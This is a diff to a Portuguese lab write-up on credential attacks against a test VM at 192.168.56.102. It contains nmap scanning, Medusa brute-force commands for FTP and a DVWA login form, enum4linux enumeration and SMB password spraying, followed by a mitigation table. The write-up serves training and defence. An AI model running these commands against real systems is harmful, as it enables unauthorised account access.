@@ -30,6 +30,7 @@ Baixar SVG do diagrama
 1. Mapeamento de Serviços (Nmap)
 
 O primeiro passo em qualquer auditoria é identificar portas abertas e versões dos serviços em execução no alvo:
+
 bash
 nmap -sV -p 21,80,139,445 192.168.56.102
 
@@ -39,6 +40,7 @@ nmap -sV -p 21,80,139,445 192.168.56.102
 Em cenários de teste controlado, utilizam-se dicionários enxutos para validar o comportamento dos serviços sem gerar sobrecarga:
 
 wordlists/users.txt
+
 text
 admin
 user
@@ -48,6 +50,7 @@ guest
 
 
 wordlists/passwords.txt
+
 text
 123456
 password
@@ -62,10 +65,14 @@ toor
 1. Força Bruta em FTP (Porta 21)
 
 O protocolo FTP não criptografa o tráfego e carece de mecanismos nativos de bloqueio por tentativas falhas.
-• Comando:bash
+
+• Comando:
+
+bash
 medusa -h 192.168.56.102 -U wordlists/users.txt -P wordlists/passwords.txt -M ftp -t 4
 
 • Análise dos parâmetros:
+
 	• -h: Endereço IP do servidor alvo.
 	• -U / -P: Arquivos contendo a lista de usuários e senhas.
 	• -M ftp: Define o módulo do protocolo FTP.
@@ -74,10 +81,14 @@ medusa -h 192.168.56.102 -U wordlists/users.txt -P wordlists/passwords.txt -M ft
 2. Automação em Formulário Web (DVWA)
 
 Em aplicações web, o ataque direciona-se à rota de autenticação, analisando a resposta HTTP para distinguir falhas de sucesso.
-• Comando (DVWA nível Low):bash
+
+• Comando (DVWA nível Low):
+
+bash
 medusa -h 192.168.56.102 -U wordlists/users.txt -P wordlists/passwords.txt -M http -m DIR:/dvwa/vulnerabilities/brute/ -m FORM:"username=^USER^&password=^PASS^&Login=Login" -m DENY-SIGNAL:"Username and/or password incorrect."
 
 • Análise dos parâmetros:
+
 	• -m DIR: Caminho relativo da página de login.
 	• -m FORM: Estrutura dos parâmetros enviados na requisição, onde ^USER^ e ^PASS^ são substituídos dinamicamente pelo Medusa.
 	• -m DENY-SIGNAL: String retornada pela página que indica falha na autenticação.
@@ -85,10 +96,15 @@ medusa -h 192.168.56.102 -U wordlists/users.txt -P wordlists/passwords.txt -M ht
 3. Enumeração e Password Spraying em SMB (Portas 139/445)
 
 Enquanto a força bruta testa várias senhas em um único usuário (gerando bloqueio de conta), o Password Spraying testa uma única senha comum em diversos usuários.
-• Etapa 1 — Enumeração de usuários válidos:bash
+
+• Etapa 1 — Enumeração de usuários válidos:
+
+bash
 enum4linux -U 192.168.56.102
-Use o código com cuidado.
-• Etapa 2 — Execução do Spraying:bash
+
+• Etapa 2 — Execução do Spraying:
+
+bash
 medusa -h 192.168.56.102 -U wordlists/users.txt -p msfadmin -M smbnt -t 2
 
 (O parâmetro -p em minúsculo define uma senha única fixa para ser testada contra toda a lista -U).
@@ -97,21 +113,22 @@ medusa -h 192.168.56.102 -U wordlists/users.txt -p msfadmin -M smbnt -t 2
 
 Para proteger infraestruturas contra as técnicas documentadas acima, aplicam-se as seguintes camadas de controle:
 
-Vetor de Ataque	Medida de Mitigação Recomendada
-Credenciais Fracas
-	Política rigorosa de senhas (mínimo de 12+ caracteres, complexidade e bloqueio de senhas vazadas).
-Tentativas Ilimitadas
-	Configuração de Account Lockout (bloqueio temporário após falhas) e uso de Fail2Ban para bloqueio de IP.
-Roubo de Credenciais
-	Implementação obrigatória de Autenticação Multifator (MFA) em serviços críticos.
-Protocolos Legados
-	Desativação do FTP tradicional em favor de SFTP (via SSH) ou FTPS.
-Formulários Web
-	Uso de CAPTCHA, Rate Limiting na camada de aplicação e regras de WAF (Web Application Firewall).
-Serviço SMB
-	Bloqueio de sessões nulas (Null Sessions), desativação do SMBv1 e exigência de assinatura digital (SMBv3).
+Vetor de Ataque			Medida de Mitigação Recomendada
+Credenciais				Política rigorosa de senhas (mínimo de 12+ caracteres, complexidade e bloqueio de senhas vazadas).
+Fracas
 
-🛡️ Medidas de Mitigação e DefesaExportar para as Planilhas
+Tentativas 				Configuração de Account Lockout (bloqueio temporário após falhas) e uso de Fail2Ban para bloqueio de IP.
+Ilimitadas
+
+Roubo de 				Implementação obrigatória de Autenticação Multifator (MFA) em serviços críticos.
+Credenciais
+
+Protocolos 				Desativação do FTP tradicional em favor de SFTP (via SSH) ou FTPS.
+Legados
+
+Formulários Web			Uso de CAPTCHA, Rate Limiting na camada de aplicação e regras de WAF (Web Application Firewall).
+
+Serviço SMB				Bloqueio de sessões nulas (Null Sessions), desativação do SMBv1 e exigência de assinatura digital (SMBv3).
 
 📚 Referências Técnicas
 
